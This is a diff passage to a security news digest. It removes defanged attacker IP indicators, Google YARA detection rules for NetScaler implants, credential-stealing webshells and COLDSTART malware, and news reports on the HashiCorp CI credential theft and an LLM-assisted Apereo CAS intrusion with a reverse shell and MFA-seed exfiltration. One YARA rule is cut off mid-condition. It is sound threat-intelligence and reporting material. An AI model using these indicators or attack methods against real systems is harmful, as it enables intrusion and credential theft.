-104.33.27[.]217
-
-Suspected Obfuscation Network IP
-
-104.34.182[.]166
-
-Suspected Obfuscation Network IP
-
-108.204.95[.]81
-
-Suspected Obfuscation Network IP
-
-134.215.20[.]85
-
-Suspected Obfuscation Network IP
-
-136.25.55[.]216
-
-Suspected Obfuscation Network IP
-
-136.30.3[.]71
-
-Suspected Obfuscation Network IP
-
-141.134.17[.]224
-
-Suspected Obfuscation Network IP
-
-142.196.99[.]19
-
-Suspected Obfuscation Network IP
-
-149.75.160[.]10
-
-Suspected Obfuscation Network IP
-
-162.221.31[.]13
-
-Suspected Obfuscation Network IP
-
-2.249.119[.]198
-
-Suspected Obfuscation Network IP
-
-204.57.248[.]246
-
-Suspected Obfuscation Network IP
-
-24.113.137[.]50
-
-Suspected Obfuscation Network IP
-
-50.246.30[.]1
-
-Suspected Obfuscation Network IP
-
-76.132.44[.]17
-
-Suspected Obfuscation Network IP
-
-Table 3: Network Indicators
-
-Detections
-
-YARA Rules
-
-NetScaler Implants (FLASHHILL, SMOKEHILL, and WINDHILL)
-
-FLASHHILL
-
-rule G_Bootkit_FLASHHILL_1 { meta: author = "Google Threat Intelligence Group (GTIG)" strings: $s_bootstrap = "FreeBSD/x86 bootstrap loader\x00" ascii $c_xor_loop = { BA 14 00 00 00 89 C8 89 D6 31 D2 F7 F6 8A 44 15 ?? 30 04 19 41 3B 4D ?? 75 ?? } $c_orchestrator = { 55 89 E5 56 53 8B 75 08 8B 5D 0C 53 56 E8 ?? ?? ?? ?? 53 56 E8 ?? ?? ?? ?? 53 56 E8 ?? ?? ?? ?? 53 56 E8 ?? ?? ?? ?? 83 C4 20 89 5D 0C 89 75 08 8D 65 F8 5B 5E C9 E9 ?? ?? ?? ?? } $c_tar_patch = { 55 89 E5 57 56 53 83 EC ?? C6 45 F0 ?? C6 45 F1 ?? C6 45 F2 ?? C6 45 F3 ?? 8D 7D ?? BE ?? ?? ?? ?? FC B9 ?? 00 00 00 F3 A5 A4 6A 04 8D 45 F0 50 E8 ?? ?? ?? ?? 6A ?? 8D 45 ?? 50 E8 ?? ?? ?? ?? } $c_httpd_filesmatch = { 55 89 E5 57 56 53 83 EC ?? 8D 7D ?? BE ?? ?? ?? ?? FC A5 A5 A5 A5 66 A5 A4 8D 7D ?? BE ?? ?? ?? ?? A5 A5 A5 A5 66 A5 C6 45 F1 ?? C6 45 F2 ?? C6 45 F3 ?? 6A 13 8D 45 ?? 50 E8 ?? ?? ?? ?? 6A 12 8D 45 ?? 50 E8 ?? ?? ?? ?? 6A 03 8D 45 F1 50 E8 ?? ?? ?? ?? } $c_httpd_phpflag = { 55 89 E5 57 56 53 83 EC ?? 8D 7D ?? BE ?? ?? ?? ?? FC A5 A5 A5 A5 66 A5 A4 C6 45 F1 ?? C6 45 F2 ?? C6 45 F3 ?? 6A 13 8D 5D ?? 53 E8 ?? ?? ?? ?? 6A 03 8D 45 F1 50 E8 ?? ?? ?? ?? } condition: filesize < 1MB and (uint32(0) == 0x0086010B and uint32(0x2002) == 0x01585442) and $s_bootstrap and $c_xor_loop and 3 of ($c_orchestrator, $c_tar_patch, $c_httpd_*) }
-
-SMOKEHILL
-
-rule G_Archiver_SMOKEHILL_3 { meta: author = "Google Threat Intelligence Group" strings: $xor_fn = { 85 f6 7e ?? 89 f6 31 c9 49 b8 cd cc cc cc cc cc cc cc 48 89 c8 49 f7 e0 48 c1 ea 02 48 83 e2 fc 48 8d 04 92 48 f7 d8 8a 84 01 [4] 30 04 0f 48 ff c1 48 39 ce 75 ?? } $xor_inline = { ( c6 45 ?? ?? | c6 85 [4] ?? ) b9 01 00 00 00 be [4] 48 bf cd cc cc cc cc cc cc cc 48 89 c8 48 f7 e7 48 c1 ea 02 48 83 e2 fc 48 8d 04 92 48 f7 d8 8a 04 06 30 [2-6] 48 ff c1 48 ff c6 48 83 f9 ?? } $bsdtar_usage = "-c Create -r Add/Replace -t List -u Update -x Extract" ascii $bsdtar_sym = "archive_read_extract2" ascii fullword $imp_system = { 00 73 79 73 74 65 6d 00 } $imp_strstr = { 00 73 74 72 73 74 72 00 } $plain_tgz = "bootloader.tgz" ascii $plain_bak = "/flash/boot/loader.bak" ascii condition: uint32(0) == 0x464c457f and filesize < 5MB and 1 of ($bsdtar_*) and ( any of ($xor_*) or (all of ($imp_*) and any of ($plain_*)) ) }
-
-WINDHILL
-
-rule G_APT_Backdoor_WINDHILL_1 { meta: author = "Google Threat Intelligence Group" strings: $api_filter = "ap_register_input_filter" ascii fullword $api_handler = "ap_hook_handler" ascii fullword $api_popen = "popen" ascii fullword $s_filter = "cache_auth" ascii fullword $s_popen_err = "popen err" ascii fullword $s_themes = "/logon/themes/" ascii $s_mod = "authnx_module" ascii fullword $k_rc4_1 = "QKabcdeDg12L" ascii fullword $k_rc4_2 = "123123123123" ascii fullword $c_magic = { 48 8B 45 ?? 48 83 C0 20 BA 10 00 00 00 48 8D 35 [4] 48 89 C7 E8 [4] 85 C0 } $c_rc4_use = { BE ?? 00 00 00 48 8D 3D [4] E8 [4] 8B 55 ?? 48 8B 45 ?? 89 D6 48 89 C7 E8 } condition: uint32(0) == 0x464c457f and uint16(0x10) == 3 and filesize < 2MB and all of ($api_*) and ( (any of ($k_rc4_*) and 1 of ($s_*)) or 3 of ($s_*) or (all of ($c_*) and 1 of ($s_*)) ) }
-
-ASP.NET Webshells (PEATWIRE, FLOATWIRE, and PHASEWIRE)
-
-PEATWIRE
-
-rule G_Credtheft_PEATWIRE_1 { meta: author = "Google Threat Intelligence Group" strings: $s1 = "get_Headers" ascii wide $s2 = "get_ValidationKey" ascii wide $s3 = "get_DecryptionKey" ascii wide $s4 = "system.web/machineKey" ascii wide $s5 = "SPRequestGuid" ascii wide $s6 = "request-id" ascii wide condition: uint16(0) == 0x5A4D and all of ($s*) }
-
-rule G_Credtheft_PEATWIRE_2 { meta: author = "Google Threat Intelligence Group" strings: $str1 = "~/_layouts/15/SignOut.aspx" ascii wide $str2 = "~/_layouts/15/errorv15.master" ascii wide $str3 = "signout_pagetitle_15" ascii wide $str4 = "function _spBodyOnLoad()" ascii wide $str5 = "Microsoft.SharePoint.WebControls" ascii wide $key1 = "xSnffF4OXMGl" $key2 = "j3xb7CTvPXAB" condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) and all of ($str*) and any of ($key*) }
-
-FLOATWIRE
-
-rule G_Credtheft_FLOATWIRE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {72??0100701f286f??00000a146f??00000a74??00001b28??00000a6f??00000a03} $p00_1 = {d0??00000128??00000a72??0100701f286f??00000a146f??00000a74??00001b28??00000a} condition: all of them }
-
-PHASEWIRE
-
-rule G_BackdoorWebshell_PHASEWIRE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {066f??00000a1673??00000a0b73??00000a0728??00000a26} $p00_1 = {6f??00000a1673??00000a0b73??00000a0728??00000a26de} condition: all of them }
-
-COLDSTART Framework
-
-Because COLDSTART runs in process memory, these rules can be run on executables carved out of memory dumps to identify memory-resident malware.
-
-COLDSTART Stage 1 (COLDSTART.CORE)
-
-rule G_Hunting_Framework_COLDSTART_1 { meta: author = "Google Threat Intelligence Group" strings: $s1 = "HttpContext" fullword $s2 = "HttpCookie" fullword $s3 = "HttpResponse" fullword $s4 = "HttpRuntime" fullword $s5 = "AppendCookie" fullword $s6 = "get_Response" fullword $s7 = "get_Cache" fullword $s8 = "get_Current" fullword $s9 = "CacheDependency" fullword $s10 = "TimeSpan" fullword $s11 = "FromHours" fullword $s12 = "System.Web.Caching" fullword $s13 = "Base64" condition: filesize < 100KB and uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550 and uint32(uint32(0x3c)+0xe8+(((uint16(uint32(0x3C)+0x18)-0x010B)>>8)*0x10)) > 0 and uint32(uint32(0x3c)+0xec+(((uint16(uint32(0x3C)+0x18)-0x010B)>>8)*0x10)) == 72 and all of them } rule G_Hunting_Framework_COLDSTART_2 { meta: author = "Google Threat Intelligence Group" strings: $c = { 14 7E [4] 23 00 00 00 00 00 00 00 ?? 28 [4] 6F [4-64] 73 [4] 6F [4] 2A } condition: filesize < 15MB and uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550 and uint32(uint32(0x3c)+0xe8+(((uint16(uint32(0x3C)+0x18)-0x010B)>>8)*0x10)) > 0 and uint32(uint32(0x3c)+0xec+(((uint16(uint32(0x3C)+0x18)-0x010B)>>8)*0x10)) == 72 and $c } rule G_Backdoor_COLDSTART_ICE_1 { meta: author = "Google Threat Intelligence Group" strings: $c_transform = { 5A 20 ?? ?? ?? ?? 66 58 65 65 20 ?? ?? ?? ?? 5A } $c_dynamic_emit = { 73 A1 00 00 0A 13 ?? [0-100] 6F A3 00 00 0A } $o1 = "CouncilorUnpertainingTelchinesNoncondescendingly" ascii $o2 = "FilthifyingHypothenuseWinterkillingProrogator" ascii $o3 = "ExauthorizeImmeasurabilitySymbology" ascii $o4 = "StalactitedLocomobileUnhelmetedTautaug" ascii $o5 = "PseudoarticulationCopaibic" ascii $o6 = "OvariotomistSpanNonrepentantSoredia" ascii $o7 = "TentilyEmbassiateUrethroprostaticHomozygosity" ascii $m1 = "ConfectingMetastannic" ascii $m2 = "CorymbedGrovellerUnpowdered" ascii $m3 = "SyncEventExecutionStep" ascii condition: uint16(0) == 0x5A4D and filesize < 300KB and (any of ($c_*)) and (2 of ($o*)) and (any of ($m*)) } rule G_Utility_COLDSTART_CORE_PILOTLIGHT_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {73??00000a6f??00000ade??28??00000a11051104147e??00000a230000000000000040} $p00_1 = {de??28??00000a11051104147e??00000a23000000000000004028??00000a6f??00000a} condition: all of them } rule G_Utility_COLDSTART_CORE_EMBER_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {130720004001008d??0000011308110611081620004001006f??00000a} $p00_1 = {73??00000a130720004001008d??000001130811061108162000400100} condition: all of them } rule G_Launcher_COLDSTART_CORE_THERMOSTAT_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1109169a6f??00000a75??00000114130b6f??00000a1305} $p00_1 = {169a6f??00000a75??00000114130b6f??00000a130516} condition: all of them } rule G_DropperMemonly_COLDSTART_CORE_BACKFIRE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {090a28??00000a72??0000700628??00000a147e??00000a230000000000000040} $p00_1 = {0a28??00000a72??0000700628??00000a147e??00000a23000000000000004028??00000a} $p01_0 = {0b28??00000a72??0000700628??00000a147e??00000a23000000000000004028??00000a} $p01_1 = {72??0000700b28??00000a72??0000700628??00000a147e??00000a230000000000000040} condition: $p00_0 and $p00_1 or $p01_0 and $p01_1 } rule G_Launcher_COLDSTART_CORE_JUMPSTART_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {28??00000a110c1f096f??00000a130e72??0100701f246f??00000a110e} $p00_1 = {6f??00000a130d28??00000a110c1f096f??00000a130e72??0100701f24} condition: all of them } rule G_DropperMemonly_COLDSTART_CORE_GLOWPLUG_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {130b28??00000a1107179a110b147e??00000a230000000000000040} $p00_1 = {75??000001130b28??00000a1107179a110b147e??00000a} condition: all of them } rule G_DropperMemonly_COLDSTART_CORE_SLATE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0a72??0000700b28??00000a72??00007006147e??00000a230000000000000040} $p00_1 = {72??0000700b28??00000a72??00007006147e??00000a23000000000000004028??00000a} condition: all of them } rule G_Launcher_COLDSTART_CORE_LENS_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0028??00000a72??0200706f??00000a75??00000113070972??0200702000010000} $p00_1 = {32??0028??00000a72??0200706f??00000a75??00000113070972??020070} $p01_0 = {0028??00000a72??0100706f??00000a75??00000113070972??0100702000010000} $p01_1 = {28??00000a72??0100706f??00000a75??00000113070972??010070200001000014} $p02_0 = {0228??00000a28??00000a72??0000706f??00000a75??000001140a6f??00000a} $p02_1 = {28??00000a28??00000a72??0000706f??00000a75??000001140a6f??00000a0b} condition: $p00_0 and $p00_1 or $p01_0 and $p01_1 or $p02_0 and $p02_1 }
-
-COLDSTART Stage 2 (COLDSTART.MODULE)
-
-rule G_Backdoor_COLDSTART_MODULE_OPAL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a7e??00000406146f??00000a178d??0000011a6f??00000a} $p00_1 = {7e??00000406146f??00000a178d??0000011a6f??00000a0b} condition: all of them } rule G_Backdoor_COLDSTART_OPAL_2 { meta: author = "Google Threat Intelligence Group" strings: $s_filename = "eprovider.font.dll" ascii wide fullword $s_provider = "wmiv2provider" ascii wide fullword $s_cache = "HttpRuntime" ascii wide fullword $s_getcache = "get_Cache" ascii wide fullword $s_invokemember = "InvokeMember" ascii wide fullword $s_webcaching = "System.Web.Caching" ascii wide fullword condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) and filesize == 4608 and all of ($s_*) } rule G_Backdoor_COLDSTART_OPAL_3 { meta: author = "Google Threat Intelligence Group" strings: $c_thread_start = { FE 06 ?? ?? ?? 06 [0-10] 73 ?? ?? ?? 0A [0-10] 73 ?? ?? ?? 0A [0-60] 6F ?? ?? ?? 0A } $s1 = "cache not found" wide $s2 = "type not found" wide $s3 = "Assembly" wide ascii $o1 = "networkbridgenetsh" ascii $o2 = "wmiv2provider" ascii $o3 = "DittanderOvergrow" ascii $o4 = "ProngbuckMooncalves" ascii $o5 = "ElectrogenesisEyewear" ascii $o6 = "HandbrakeUnepilogued" ascii $k1 = "gnFK3s" wide $k2 = "kRtQe" wide $k3 = "Y5p" wide condition: uint16(0) == 0x5A4D and filesize < 25KB and (any of ($c_*)) and (3 of ($s*)) and (3 of ($o*)) and (any of ($k*)) } rule G_Datamine_COLDSTART_MODULE_COBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1f0a28??00002b2d??11151f0d28??00002b2c??11151f22} $p00_1 = {28??00002b2d??11151f0d28??00002b2c??11151f2228??00002b} condition: all of them } rule G_DropperMemonly_COLDSTART_MODULE_LIMESTONE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2c??28??00000a09086f??00000a147e??00000a23000000000000004028??00000a} $p00_1 = {6f??00000a2b??28??00000a09086f??00000a147e??00000a230000000000000040} condition: all of them } rule G_Dropper_COLDSTART_MODULE_OBSIDIAN_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a189a6f??00000a74??00000113050972??0000702000010000} $p00_1 = {8d??0000016f??00000a189a6f??00000a74??00000113050972??000070} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {06189a6f??00000a06199a202801000014} $p00_1 = {199a20280100001414178d??0000016f??00000aa5??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_ALABASTER_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {000772??0300701f246f??00000a120b28??00000a6f??00000a130f} $p00_1 = {110a6f??00000aa5??000001130b08120b28??00000aa5??000001130c} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_2 { meta: author = "Google Threat Intelligence Group" strings: $c_dispatcher = { 02 17 8D 03 00 00 01 6F ?? ?? ?? 0A 0A 06 1A 9A 72 ?? ?? ?? 70 28 ?? ?? ?? 0A 2C } $c_unload = { 28 ?? ?? ?? 0A 28 ?? ?? ?? 0A 72 ?? ?? ?? 70 2A } $s_namespace = "WebApi.networkhelper.cemanager" wide ascii $s_fail_marker = "FBycPU" wide ascii $s_unload_marker = "I50c23d" wide ascii condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) // PE Header Check and filesize < 50KB and $c_dispatcher and $c_unload and all of ($s_*) } rule G_Recon_COLDSTART_MODULE_BLACKICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120128??00000a72??00007028??00000a6f??00000a2628??00000a1e33} $p00_1 = {72??00007028??00000a6f??00000a2628??00000a1e33??0672??000070} condition: all of them } rule G_Recon_COLDSTART_MODULE_CHILL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {13111e28??00000a131211051f1111121e1208} $p00_1 = {131120e803000028??00000a131320e8030000131411051f191113} condition: all of them } rule G_Recon_COLDSTART_MODULE_GARNET_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1305200002000073??00000a130612041105200002000011062000020000} $p00_1 = {73??00000a1305200002000073??00000a13061204110520000200001106} condition: all of them } rule G_Recon_COLDSTART_MODULE_ICEDCOFFEE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {a5??000002130a1208120828??00000a11076a5828??00000a} $p00_1 = {a5??000002130b1208120828??00000a11076a5828??00000a} condition: all of them } rule G_Recon_COLDSTART_MODULE_JADE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {110920c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a} $p00_1 = {20c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a1109} condition: all of them } rule G_Recon_COLDSTART_MODULE_MARBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120afe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a} $p00_1 = {fe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a8c??000002} $p01_0 = {1f157d??000004120d068e697d??000004120dd0??000002} $p01_1 = {d17d??000004120811097d??000004071208120228??000006} condition: $p00_0 and $p00_1 or $p01_0 and $p01_1 } rule G_Recon_COLDSTART_MODULE_PEBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {262572??000070067b??000004766c28??00000628??00000a} $p00_1 = {6c28??00000628??00000a6f??00000a262572??00007012007c??000004} condition: all of them } rule G_Recon_COLDSTART_MODULE_SNOWDRIFT_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {130a38??000000120b110828??00000a110bd0??00000228??00000a28??00000a} $p00_1 = {28??00000aa5??000002130c120b28??00000a1308110811096a} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOEPICK_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1b9a1f286f??00000a130620000001008d??00000113071c} $p00_1 = {9a1f286f??00000a130620000001008d??00000113071c8d??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOPAZ_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2b??7e??0000041b33??11046f??00000a0428??00000609} $p00_1 = {80??00000406199a28??00000a80??0000047e??0000041a33} condition: all of them } rule G_Recon_COLDSTART_MODULE_TUNDRA_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0d38??0000001107099a1308061f0a8d??000001} $p00_1 = {38??0000001107099a1308061f0a8d??00000125} condition: all of them } rule G_Tunneler_COLDSTART_MODULE_SOLSTICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0659200000040028??00000a2b??20000004008d??000001130428??00000a} $p00_1 = {130cde??0439??feffff06043f??feffffde??09} condition: all of
 
 ### [Attackers Have Found a New Target: Organisation’s Own AI](https://news.google.com/rss/articles/CBMiswFBVV95cUxPVGp2Z3FBbTRpTnBRZHhJR3R3dl9jRkF1SGhzWW53RXlQOG83c1VtdHFqdzZuamJ2QkdRTDd3UkNnNVlMRHJnTDM3NkZZMGVIRUpEQk96MlR5ZnFiSTVRaXh1d1RYbVc2RHlFQlZHVE1Sa0dRZlU2bzlDUUlXZkI1aThweTM0OWFrQ2RENzZqQnNSOGUzenpGRmtCa0NNZG1Xd2VPUjVyMVB0NVI1TDIwdEpyTQ?oc=5)
 2026-12-10 · Google News: BCG Platinion · BCG Platinion
@@ -11882,51 +11387,6 @@ As of the time of reporting, it remains unclear just how many jails may have had
 
 Handala has previously made the headlines for a series of attacks including ones which saw them claim the leak of US Marines data, the leaking of messages from FBI Director Kash Patel's personal Gmail account, and the wiping devices belonging to medical technology giant Stryker.
 
-### [Why the HashiCorp breach is more dangerous than a source-code compromise](https://www.csoonline.com/article/4257890/why-the-hashicorp-breach-is-more-dangerous-than-a-source-code-compromise.html)
-2026-12-08 · CSO Online
-
-> Attackers have compromised two automated accounts belonging to HashiCorp and used them to steal credentials from the company’s software development and release infrastructure,...
-
-Attackers have compromised two automated accounts belonging to HashiCorp and used them to steal credentials from the company’s software development and release infrastructure, potentially putting users of Terraform, Vault, and other products at risk.
-
-The attackers used the accounts to push malicious branches containing credential-stealing GitHub Actions workflows and Go tests to 12 HashiCorp repositories, according to application security firm Aikido Security.
-
-“These credentials are what an actor needs to build, sign and publish a release,” Aikido researchers explained in a blog post. “Until HashiCorp confirms that exposed credentials have been rotated and the compromise remediated, hold off on new releases of affected projects.”
-
-The compromised repositories included those for HashiCorp Vault, Packer, the developer portal, and Terraform providers for AWS, Google Cloud, and Microsoft Azure. Aikido also found evidence suggesting that the HCP Terraform provider was affected.
-
-The researchers added that Aikido did not find any malicious code in any default or release branch, published release, or production deployment of HashiCorp’s developer website at the time of its investigation. The theft, however, leaves future releases potentially exposed.
-
-HashiCorp acknowledged suspicious activity involving its continuous integration (CI) systems on December 5 and said it was investigating potential unauthorized access to credentials used in its build, signing, and distribution processes. The company has restricted new software releases as a precaution while it investigates and rotates potentially affected credentials.
-
-“Temporarily avoid automated upgrades of Terraform, providers, and other HashiCorp software while we complete our investigation and rotate potentially affected signing credentials,” the company advised.
-
-Compromised bots became exfiltration agents
-
-According to Aikido, the attackers used two HashiCorp bot accounts, “hc-github-team-secure-vault-core” and “hashibot-web,” to push temporary branches to the said repositories.
-
-The branches contained GitHub Actions workflows and Go test files designed to harvest secrets and cloud identity tokens available to the repositories’ CI/CD environments. The malicious workflows were posing as routine development tasks, with names such as “docs-check” and “docs-link-check,” and were configured to execute when their respective branches were pushed.
-
-Where the workflows could not access the desired credentials, the attackers opened pull requests containing malicious Go tests to trigger the repositories’ own testing pipelines.
-
-Aikido found proof of credentials leaving the CI/CD environments of at least six repositories. The stolen information included AWS and Azure cloud credentials, GitHub tokens, Artifactory publishing credentials, a Terraform Registry synchronization token, and credentials for Signore, HashiCorp’s internal signing service.
-
-The attackers also obtained a Vercel API token and associated credentials from the developer portal repository. These could potentially allow them to redeploy HashiCorp’s developer website, which hosts download links and installation instructions for its products.
-
-Most of the malicious branches were subsequently deleted, and the associated pull requests were closed within minutes. Aikido also found instances where stolen credentials were exposed through AI job logs, including values encoded in hexadecimal to evade GitHub’s automatic secret masking.
-
-Stolen signing keys put future releases at risk
-
-Terraform verifies provider signatures and checksums during installation. However, the theft of release-signing credentials means an attacker could potentially sign a malicious release with credentials that would otherwise be trusted by users.
-
-The stolen Artifactory and Terraform Registry tokens could also help an attacker publish malicious build artifacts and distribute compromised provider releases through established channels.
-
-Aikido warned that the signing credentials alone should no longer be considered sufficient proof of authenticity for new releases until rotation is confirmed. Existing Terraform lock files, meanwhile, retain checksums for previously selected provider versions and can help protect users against unintended changes.
-
-The researchers recommended that users pin exact versions of affected Terraform providers, Vault, and Consul, retain their “.terraform.lock.hcl” files, and temporarily suspend automatic upgrades.
-
-“Hold off on new releases and do not copy install commands from a web page without checking them against another source,” the researchers warned, adding “Check published checksums before installing HashiCorp packages and only use packages published prior to 5 December.”
-
 ### [LG Energy Recovers After Cyber-Attack Forced Global Shutdown](https://www.infosecurity-magazine.com/news/lg-energy-recovers-cyberattack/)
 2026-12-08 · Infosecurity Magazine
 
@@ -14156,69 +13616,6 @@ DIVD forensics report
 
 UK AI Security Institute GPT-6 report
 
-### [AI-Assisted Hacker Breaches Apereo CAS Servers, Steals About 9,000 MFA Secrets](https://thehackernews.com/2026/12/ai-assisted-hacker-breaches-apereo-cas.html)
-2026-12-07 · The Hacker News
-
-> An unknown threat actor has been observed leveraging a large language model (LLM)-assisted workflow to target three different entities, with each attack "faster and more...
-
-An unknown threat actor has been observed leveraging a large language model (LLM)-assisted workflow to target three different entities, with each attack "faster and more technically complex than the last."
-
-According to CrowdStrike Counter Adversary Operations (CAO), the "human guided agentic attack" took place between October 4 and 9, 2026, and involved the attacker compromising the Apereo Central Authentication Service (CAS), an open-source single sign-on (SSO) solution widely used in enterprise environments.
-
-"The threat actor adapted to each environment in real time and executed at machine speed," the cybersecurity company said in a technical report published today.
-
-"By the third intrusion, against a load-balanced three-node cluster, the threat actor reverse-engineered a proprietary encryption class in under six minutes using only tools already present on the host. This is largely due to the attacker leveraging a human-guided LLM agent to rapidly execute commands and improve across each successive intrusion."
-
-The attacks have been found to target a U.S. logistics company, a multinational insurance company, and a U.S. insurance company. Although the exact initial exploit vector used in these intrusions has not been directly observed, evidence points to a Spring Expression Language (SpEL) injection vulnerability in Apereo CAS that was patched in September 2026.
-
-The fact that it has no assigned CVE identifier might have complicated patch management efforts, especially given the severity of the flaw and its ability to facilitate unauthenticated command execution on a CAS server simply by sending a crafted theme header to the public login endpoint without requiring any credentials, secrets, user interaction, optional CAS modules, writable files, or outbound connection.
-
-"The issue addressed here is not tied or connected to a specific feature or extension of the CAS software, and ultimately will lead to remote code execution attempts," the project maintainers said in a community blog post in September 2026.
-
-"While the affected area largely has to do with UI, the specific nature of the issue has nothing to do with whether the CAS deployment has customized the user interface or runs with a custom theme. You are affected if you simply run CAS."
-
-Following successful exploitation, the attacker is said to have conducted credential harvesting and attempted lateral movement, actions that are consistent with initial access broker (IAB) operations that typically serve as precursors for ransomware attacks.
-
-Some of the notable post-exploitation actions observed against the three targets are listed below -
-
-Establish a reverse shell to download a custom Java toolkit to harvest credentials.
-
-Unsuccessfully attempt a Linux kernel local privilege escalation (LPE) and container escape by exploiting CVE-2026-52910.
-
-Exfiltrate about 9,000 TOTP seeds from the Oracle multi-factor authentication (MFA) database, Kerberos keytabs, SAML signing keys, and OAuth/JWT signing material.
-
-Implant an attacker-controlled SSH key with the name "root@blackfyre" into the authorized_keys file.
-
-Use an SSH reverse tunnel and a Python TLS proxy in an attempt to establish a reverse tunnel to 84.75.40[.]95.
-
-Run a cleanup command to terminate processes, remove the added SSH key, and delete malicious Python scripts.
-
-Conduct Lightweight Directory Access Protocol (LDAP) exploration and Active Directory (AD) reconnaissance.
-
-Search for credentials on mounted NFS such as properties files, SQL dumps, and configuration files.
-
-Attempt to login on VMware vCenter via REST API.
-
-Besides adapting quickly to the target environment, the activity has been characterized by pauses ranging from eight to 21 minutes between bursts of activity, indicating manual intervention at key stages of the attack life cycle. This assessment is based on three factors -
-
-Use of exfiltrated data to inform subsequent attack steps.
-
-Strategic transitions from one attack phase to the next.
-
-Building and debugging scripts and tools following failures.
-
-"Additionally, the activity in the first case, targeting a U.S. logistics company, included the Linux command clear before major phase transitions, indicating an operator was following a live terminal during the attack," CrowdStrike said.
-
-"What's more, each successive intrusion appeared more refined than the last. The attacks became more precise and exhibited increasingly complex capabilities each time, suggesting the threat actor used a skill harness or setup designed to continuously learn from one attack to the next to streamline the agent."
-
-The use of living-off-the-land (LotL) tactics to evade detection, coupled with short dwell times and high-velocity agentic execution, represents a challenge to defenders, not only narrowing the response window, but also impede attribution efforts.
-
-It's suspected that the attacker likely has used models such as dealignai/MiMo-V2.6-Flash-RL-UNCENSORED or Zhipu AI's GLM-5.3, based on the high level of command complexity and the absence of refusal or safety leakage. The activity has not been attributed to any known threat actor or group.
-
-"While a few language artifacts suggest a Turkish-speaking operator, analysis of the activity’s time frame indicates the threat actor operated in a time zone between UTC+7 and UTC+10 (or even UTC-8 to UTC-6) and worked on Monday, Friday, and Sunday outside of standard Turkish business hours," CrowdStrike said.
-
-"This activity overall demonstrates how AI tooling is currently enabling threat actors to rapidly improve their operations in real time, in scope and quality."
-
 ### [HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault](https://www.infosecurity-magazine.com/news/hashicorp-ci-breach-signing-keys/)
 2026-12-07 · Infosecurity Magazine
 
@@ -14907,9 +14304,6 @@ SEE EVO IN ACTION
 Secure AI adoption at scale with Evo
 
 Get a suite of agent-native security solutions that secure, protect, and govern AI-driven development across three loops: the code artifact, the AI workforce, and the AI applications teams build.
-
-### [India’s 2027 cybersecurity alert: Why bigger budgets may not be enough to stop AI attacks](https://news.google.com/rss/articles/CBMi2gFBVV95cUxOVG5oZGVSRTdteXpwampiMUlQRnFQbm1wU2ZZQ0tMdEIxbXZ4ZzdSMHJHc1V3Z0NscGw5NHhObThvaVgxanRPQU90eEVlTWY5RHIwNUNJX3ZwbXd5Zk96aERJZ1hYSEtFZG5uVFMwV21GeGpQU3A2c2dEaF83bXM0NFdncUEwWHk3emxmT2xCdHlsaHowU1J2Ym01ZFBMaEhad0Z5ZlF4MkdyX0drSE16N0pWOFhVbkgwUGVMVHBjVndITFlHSHEyTGpGMHJjN1pLTHhuRUhCUXVYQQ?oc=5)
-2026-12-07 · Google News: PwC · PwC
 
 ### [Age of Entitlement: Securing Entra's access packages](https://securitylabs.datadoghq.com/articles/entra-access-packages-part-3-security/)
 2026-12-07 · Datadog Security Labs · Microsoft Security
@@ -27004,6 +26398,9 @@ HBHC is an emerging cybercriminal group, with its first victim published on Nove
 
 The FIFA incident comes a few days after Spain’s top professional football league LaLiga revealed a data breach which resulted in the compromise of fans’ personal data.
 
+### [Ransomware Attacks Spike 23% in October with Recovery Taking Weeks](https://news.google.com/rss/articles/CBMihgFBVV95cUxPNnRfenpseEhzb3lQa19FOThBLXlZclpfcS1qZnp1YjJHeUV6d2tiNFpvZnJnWkFUWFpYQkRUOUkzLWVIWW1KLWpQN2pRWlpPNno2eFRreldrUm9WaVVfZFRMdFhaYjhOdW5CXzRqanBHTk1lSlBRUGw3Q1hMQkRfQ1kyTVBJZw?oc=5)
+2026-11-27 · Google News: NCC Group · NCC Group
+
